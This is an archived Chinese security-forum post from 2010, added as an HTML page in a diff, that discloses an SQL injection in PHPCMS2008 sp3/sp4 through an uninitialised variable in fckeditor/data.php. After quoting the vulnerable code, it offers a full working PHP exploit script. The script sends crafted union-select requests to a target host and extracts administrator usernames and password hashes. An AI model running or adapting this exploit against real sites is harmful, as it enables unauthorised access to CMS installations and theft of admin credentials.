@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>PHPCMS2008 sp3、sp4 SQL注入漏洞 &amp; exp</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>PHPCMS2008 sp3、sp4 SQL注入漏洞 &amp; exp</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-07-27 01:29:34
+
+<br>
+
+浏览：3515
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">PHPCMS2008 sp3、sp4 SQL注入漏洞 &amp; exp</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-07-27 01:29:34</span>
+<span class="meta_comments"><a href="articles-1354.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3515</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">很简单的小漏洞，很早就发现了，5月初丢t00ls核心了，又两个多月过去了，咋就没人公布呢。。。算了，最近没啥文章，把这个发上来凑凑数。<br>
+<br>
+<strong>看代码的时候是sp3、sp4都存在问题，不过刚刚下了一份最新的sp4版本，已经修复此问题了！</strong><br>
+<br>
+又是未初始化，又是全局...国内的程序很多就是模拟全局，于是带来问题...想当初那个dz不也是么...还有很多php程序这样...对于程序员来说也许方便，但安全...漏洞文件是：fckeditor/data.php ，由于$where_time没初始化，所以可以直接union select 读想要读取的数据~先看看问题代码：<div id="code0"><pre><code class="php">...<br>
+switch($action)<br>
+{<br>
+case '':<br>
+if($data == '') exit;<br>
+if(CHARSET != 'utf-8') $data = iconv('utf-8', CHARSET, $data);<br>
+$db-&gt;query("INSERT INTO ".DB_PRE."editor_data SET userid='$_userid', editorid='$editorid', ip='".IP."', created_time='".TIME."', data='$data'");<br>
+echo 'ok';<br>
+break;<br>
+<br>
+case 'get':<br>
+$hour = intval($hour);<br>
+if($hour&gt;1)<br>
+{<br>
+$hour_start = TIME - $hour*3600;<br>
+$hour_end = TIME - ($hour-1)*3600;<br>
+$where_time = " created_time&gt;=$hour_start AND created_time&lt;=$hour_end";<br>
+}<br>
+elseif($hour==1)<br>
+{<br>
+$hour_end = TIME - 3600;<br>
+$where_time = "created_time&gt;=$hour_end";<br>
+}<br>
+$data = array();<br>
+$result = $db-&gt;query("SELECT `created_time`,`id` FROM ".DB_PRE."editor_data WHERE userid=$_userid AND editorid='$editorid' AND $where_time ORDER BY id DESC");//正常情况下$where_time未初始化，可以通过全局用get赋值<br>
+while($r = $db-&gt;fetch_array($result))<br>
+{<br>
+$r['created_time'] = date('Y-m-d H:i:s', $r['created_time']);<br>
+$data[] = $r;<br>
+}<br>
+$db-&gt;free_result($result);<br>
+echo json_encode($data);<br>
+break;<br>
+...</code></pre></div>很简单很清晰，很明朗的注入漏洞，一目了然，很多人知道了，就是不发。。。无语。给个exp吧：<div id="code1"><pre><code class="php">&lt;?php<br>
+<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+PhpCms2008 sp3 "fckeditor/data.php" SQL injection<br>
+Admin credentials disclosure exploit<br>
+BY oldjun([url]www.oldjun.com[/url]) from ([url]www.t00ls.net[/url])<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;3) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname),without"http://"<br>
+path: path to phpcms<br>
+Example:<br>
+php '.$argv[0].' localhost /<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$prefix="phpcms_";<br>
+<br>
+//Need to modify!!!<br>
+$cookie="GkvhDogqvGusername=oldjun; GkvhDogqvGauth=UzEPAQ5XAFFTAlBQVlxTBVEEDlVUUAANUQQGDwZaXFRRWw%3D%3D; GkvhDogqvGcookietime=0";<br>
+$agent="Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0; Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1) ; .NET CLR 2.0.50727)";<br>
+//Remember to modify!!!<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*get&nbsp; &nbsp;$prefix*/<br>
+$packet ="GET ".$path."fckeditor/data.php?action=get&amp;where_time=/**/union/**/select HTTP/1.1\r\n";<br>
+$packet.="User-Agent: ".$agent."\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (eregi("in your SQL syntax",$html))<br>
+{<br>
+$temp=explode("From ",$html);<br>
+if(isset($temp[1])){$temp2=explode("product",$temp[1]);}<br>
+if($temp2[0])<br>
+$prefix=$temp2[0];<br>
+echo "[+]prefix -&gt; ".$prefix."\r\n\r\n";<br>
+}else{<br>
+echo "Login first!Pls modify cookie and agent!";<br>
+die();&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+}<br>
+echo "[~]exploting now,plz waiting\r\n\r\n";<br>
+<br>
+$packet ="GET ".$path."fckeditor/data.php?action=get&amp;where_time=1=2%20union%20all%20select%201,concat(username,0x7C0D0A,password)%20from%20".$prefix."member%20where%20groupid=1%23 HTTP/1.1\r\n";<br>
+$packet.="User-Agent: ".$agent."\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (!eregi("created_time",$html)){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $packet."\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo $html."\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;die("Exploit failed...");<br>
+}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$pattern="/(\[.*?\])/si";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;preg_match($pattern,$html,$pg);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$html=str_replace("\\r\\n","",$pg[1]);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//echo $html;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$result=json_decode($html);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$num=count($result);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "[+]Admin number -&gt; ".$num."\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;for($i=0;$i&lt;$num;$i++){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; echo "[+]No.".$i."(username|password) -&gt; ".$result[$i]-&gt;{"id"}."\r\n";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;echo "\r\nExploit succeeded...\r\n";<br>
+}<br>
+?&gt;</code></pre></div>最近漏洞很多，涉及各款CMS、BBS、SHOP...请大家及时关注！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
